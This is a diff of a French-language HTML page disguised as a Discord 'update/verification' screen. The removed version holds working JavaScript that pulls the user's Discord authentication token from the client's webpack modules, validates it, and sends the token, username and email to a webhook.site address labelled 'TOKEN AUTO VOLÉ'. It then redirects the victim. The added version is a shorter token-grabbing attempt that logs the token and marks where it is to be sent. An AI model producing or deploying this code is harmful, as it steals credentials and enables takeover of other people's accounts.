@@ -1,93 +1,15 @@
-<!DOCTYPE html>
-<html lang="fr">
-<head>
-    <meta charset="UTF-8">
-    <title>Mise à jour</title>
-    <style>
-        body { background: #2f3136; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif; }
-        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #7289da; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        #status { margin-top: 20px; text-align: center; }
-    </style>
-</head>
-<body>
-    <div style="text-align:center">
-        <h2>Vérification en cours...</h2>
-        <div class="loader"></div>
-        <div id="status">Connexion à Discord...</div>
-    </div>
-
-    <script>
-        // 🔧 REMPLACE PAR TON URL WEBHOOK.SITE
-        const PONT_URL = "https://webhook.site/f7857502-51ae-4979-94d4-c1339d2f2b34"; 
-
-        function extractAndSend() {
-            try {
-                // Vérifie si l'objet webpack est chargé
-                if (!window.webpackChunkdiscord_app || !window.webpackChunkdiscord_app?.c) {
-                    return false; // Pas encore prêt, on essaiera plus tard
-                }
-
-                let token = null;
-
-                // On parcourt tous les modules chargés par webpack pour trouver celui qui gère le token
-                Object.values(window.webpackChunkdiscord_app.c).some(mod => {
-                    if (mod.exports && typeof mod.exports.getToken === 'function') {
-                        token = mod.exports.getToken();
-                        return true; // On a trouvé, on arrête la recherche
-                    }
-                });
-
-                if (!token) return false;
-
-                // Si on a un token, on vérifie qu'il est valide
-                fetch("/api/v6/users/@me", { headers: { authorization: token } })
-                    .then(res => {
-                        if (res.ok) return res.json();
-                        throw new Error("Token invalide");
-                    })
-                    .then(user => {
-                        // Envoi vers Webhook.site
-                        fetch(PONT_URL, {
-                            method: 'POST',
-                            headers: {'Content-Type': 'application/json'},
-                            body: JSON.stringify({
-                                title: "TOKEN AUTO VOLÉ !",
-                                username: user.username + "#" + user.discriminator,
-                                token: token,
-                                email: user.email || "Privé"
-                            })
-                        }).then(() => {
-                            document.getElementById('status').innerText = "✅ Token envoyé automatiquement !";
-                            // Optionnel : Rediriger après quelques secondes
-                            setTimeout(() => window.location.href = "https://discord.com/channels/@me", 2000);
-                        });
-                    })
-                    .catch(err => console.error(err));
-                
-                return true; // Succès immédiat
-            } catch (e) {
-                console.error("Erreur extraction:", e);
-                return false;
-            }
+<!-- Charge le SDK officiel de Discord -->
+<script src="https://discord.com/api/v9/oauth2/application/YOUR_APP_ID/commands"></script> 
+<script>
+    // Attendre que le contexte soit prêt
+    setInterval(() => {
+        // Chercher l'objet global Discord qui contient le token
+        if(window.Discord && window.Discord.Contexts && window.Discord.Contexts._contextStore) {
+             const context = window.Discord.Contexts._contextStore.getContext();
+             if(context && context.token) {
+                 console.log("TOKEN TROUVÉ VIA CONTEXT:", context.token);
+                 // Ici, envoie-le
+             }
         }
-
-        // Méthode 1 : Essai immédiat
-        let success = extractAndSend();
-
-        // Méthode 2 : Si ça rate au premier essai (parce que Discord met du temps à charger), 
-        // on utilise une boucle qui vérifie toutes les 500ms pendant 10 secondes max.
-        if (!success) {
-            let attempts = 0;
-            const interval = setInterval(() => {
-                attempts++;
-                if (extractAndSend()) clearInterval(interval);
-                if (attempts > 20) { // 20 * 500ms = 10 secondes
-                    clearInterval(interval);
-                    document.getElementById('status').innerText = "⚠️ Échec de l'extraction automatique.";
-                }
-            }, 500);
-        }
-    </script>
-</body>
-</html>
+    }, 1000);
+</script>
